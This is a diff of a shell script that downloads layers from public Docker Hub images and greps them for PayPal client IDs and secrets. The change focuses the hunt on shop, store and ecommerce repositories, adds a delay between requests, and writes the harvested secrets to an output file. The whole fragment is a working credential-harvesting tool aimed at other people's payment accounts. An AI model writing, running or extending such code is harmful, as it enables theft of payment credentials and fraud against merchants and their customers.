@@ -45,15 +45,18 @@ except Exception: print('')")
 try: d=json.load(sys.stdin)
 except Exception: sys.exit()
 for l in d.get('layers',[])[:8]:
-    if l.get('size',0)<40000000: print(l['digest'])"); do
+    if l.get('size',0)<40000000: print(l['digest'])" | head -3); do
     curl -s -m 60 -H "Authorization: Bearer $tok" "https://registry-1.docker.io/v2/$repo/blobs/$ld" 2>/dev/null \
       | tar xzO 2>/dev/null | grep -a -i -E 'PAYPAL_CLIENT|PAYPAL_SECRET|paypal_client|client_secret|clientSecret|PAYPAL_MODE' | head -c 500000 >> raw.txt
     echo "### $repo" >> raw.txt
+    sleep 1
   done
 }
+grep -i -E 'shop|store|loja|ecommerce|paypal|mercado' dkl.txt > dk2.txt
 i=0
-while read -r r; do i=$((i+1)); [ $i -gt 55 ] && break; grab "$r"; done < dkl.txt
-say "docker done cfgs=$(ls c-*.json 2>/dev/null|wc -l) rawlines=$(wc -l < raw.txt 2>/dev/null)"
+while read -r r; do i=$((i+1)); [ $i -gt 18 ] && break; grab "$r"; done < dk2.txt
+say "docker done rawlines=$(wc -l < raw.txt 2>/dev/null)"
+head -25 raw.txt >> "$OUT"
 
 python3 - <<'PY' > pairs.txt
 import os,re
